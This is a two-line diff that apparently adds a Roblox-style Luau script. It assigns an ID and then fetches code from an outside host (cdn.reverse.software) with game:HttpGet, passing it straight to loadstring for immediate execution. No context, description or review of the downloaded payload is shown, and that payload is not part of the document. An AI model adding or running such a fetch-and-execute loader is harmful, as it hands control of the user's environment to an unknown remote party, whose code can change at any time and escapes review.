@@ -1,0 +1,2 @@
+ID="1009da3b-eba3-46ba-b630-ad4af05e31f8";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
